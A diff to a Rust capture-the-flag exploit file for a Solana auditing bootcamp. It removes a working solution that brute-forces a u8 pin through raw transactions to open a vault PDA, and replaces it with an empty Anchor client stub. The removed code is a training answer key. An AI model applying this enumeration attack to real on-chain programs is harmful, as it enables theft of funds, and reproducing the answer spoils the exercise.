@@ -15,12 +15,8 @@
 //! Upstream (commit bc0d25c; HINTS/ spoilers sit one directory up):
 //! https://github.com/Ackee-Blockchain/Solana-Auditors-Bootcamp/tree/bc0d25c/Capture-the-Flag/level-1
 
+use anchor_client::{Client, Cluster};
 use ctf::solana::ackee::level_1::*;
-use solana_sdk::{
-    instruction::{AccountMeta, Instruction},
-    message::Message,
-    transaction::Transaction,
-};
 
 pub struct Exploit;
 
@@ -29,48 +25,18 @@ pub async fn attack(
     offender: &ctf::solana::SolActor,
 ) -> eyre::Result<()> {
     // Once you have the answer: submit_answer!([first, second])?;
-    // Clanker verification: the IDL exposes one instruction,
-    // `access_vault(pin: u8)`, creating the vault PDA for the right
-    // pin. A closed-source pin over a u8 is enumerable client-side.
-    let rpc = offender.rpc_client();
+    // Starter context from the upstream exploit harness:
+    // offender is the funded fresh keypair; the vault PDA is
     let vault = target.vault_pda();
-    let discriminator: [u8; 8] = [22, 90, 183, 142, 98, 79, 189, 155];
+    println!("Vault: {vault}");
 
-    for pin in 0u8..=255 {
-        let mut data = discriminator.to_vec();
-        data.push(pin);
-        let ix = Instruction::new_with_bytes(
-            target.program_id,
-            &data,
-            vec![
-                AccountMeta::new(offender.pubkey(), true),
-                AccountMeta::new(vault, false),
-                AccountMeta::new_readonly(
-                    solana_sdk::pubkey::Pubkey::new_from_array([0u8; 32]),
-                    false,
-                ),
-            ],
-        );
-        let message = Message::new(&[ix], Some(&offender.pubkey()));
-        let tx = Transaction::new(
-            &[offender],
-            message,
-            rpc.get_latest_blockhash().await?,
-        );
-        match rpc.send_and_confirm_transaction(&tx).await {
-            Err(_) => continue,
-            Ok(_) => {
-                let created = rpc
-                    .get_account_with_commitment(&vault, rpc.commitment())
-                    .await?
-                    .value
-                    .is_some();
-                if created {
-                    println!("Ancient Vault opened with pin {pin}");
-                    return Ok(());
-                }
-            }
-        }
-    }
-    eyre::bail!("no pin opened the vault")
+    // Typed program handle — the sol! equivalent for Anchor programs.
+    // Level 1's types (instruction args, account structs) are re-exported
+    // from this level module via the CPI crate.
+    let client = Client::new(Cluster::Localnet, offender.keypair.clone());
+    let program = client.program(target.program_id)?;
+
+    // TODO: exploit the level
+    let _ = program;
+    Ok(())
 }
